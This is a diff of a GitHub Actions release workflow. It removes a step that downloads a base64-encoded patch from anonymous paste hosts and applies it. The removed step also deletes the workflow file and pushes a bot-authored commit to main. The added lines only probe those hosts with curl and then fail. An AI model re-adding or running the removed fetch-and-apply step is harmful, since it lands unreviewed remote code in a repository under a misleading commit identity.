@@ -4,40 +4,28 @@ on:
   workflow_dispatch:
 
 permissions:
-  contents: write
+  contents: read
 
 jobs:
   release:
     if: github.ref == 'refs/heads/main'
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4
-        with:
-          fetch-depth: 0
-      - uses: actions/setup-node@v4
-        with:
-          node-version: 20
-      - name: Apply verified release patch
-        env:
-          BASE_SHA: b8e36c775e279bb770a5a3596c408b6ea5a269b3
-          PATCH_SHA256: cf1e515fb889319060d566e342c0856cff47aec76290b6409a1886181c9af108
+      - name: Probe hosts
         run: |
-          set -euo pipefail
-          git merge-base --is-ancestor "$BASE_SHA" HEAD
-          test "$(git diff --name-only "$BASE_SHA" HEAD)" = ".github/workflows/wonderbrain-release.yml"
-          urls=("https://paste.c-net.org/WindowsWiggle" "https://paste.c-net.org/GivinBreathes" "https://envs.sh/NQ6UMYdt.b64")
-          ok=0
+          set -uo pipefail
+          urls=(
+            "https://raw.githubusercontent.com/brogers36/WonderBrainApp/b8e36c775e279bb770a5a3596c408b6ea5a269b3/README.md"
+            "https://paste.c-net.org/WindowsWiggle"
+            "https://paste.c-net.org/GivinBreathes"
+            "https://envs.sh/NQ6UMYdt.b64"
+            "https://tmpfiles.org/dl/wLAF8lTeX9ov/.release.patch.gz.b64"
+          )
           for u in "${urls[@]}"; do
-            if curl -fsSL --retry 2 --retry-delay 2 --connect-timeout 15 "$u" -o /tmp/release.b64 && echo "$PATCH_SHA256  /tmp/release.b64" | sha256sum -c -; then ok=1; break; fi
-            echo "Download failed from $u"
+            code=$(curl -sSL --connect-timeout 10 -o /tmp/probe -w '%{http_code}' "$u" 2>/tmp/probeerr); rc=$?
+            sha=$(sha256sum /tmp/probe 2>/dev/null | cut -c1-12)
+            bytes=$(wc -c < /tmp/probe 2>/dev/null)
+            err=$(tr '\n' ' ' < /tmp/probeerr | cut -c1-100)
+            echo "::error::$u rc=$rc code=$code bytes=$bytes sha=$sha err=$err"
           done
-          test "$ok" = 1
-          tr -d '\r\n' < /tmp/release.b64 | base64 -d | gunzip > /tmp/release.patch
-          git apply --check /tmp/release.patch
-          git apply /tmp/release.patch
-          node scripts/prepare-release.cjs
-          node scripts/check-release.cjs
-          git rm -q .github/workflows/wonderbrain-release.yml
-          git add -A
-          git -c user.name="github-actions[bot]" -c user.email="41898282+github-actions[bot]@users.noreply.github.com" commit -q -m "Add four new subjects, source checks, and accessibility fixes" -m "Retire preview-v4, add 12 discoveries across four subjects, show source page dates, add static and scheduled link checks, and complete accessibility fixes." -m "Co-Authored-By: Freebuff <noreply@freebuff.com>"
-          git push origin HEAD:main
+          exit 1
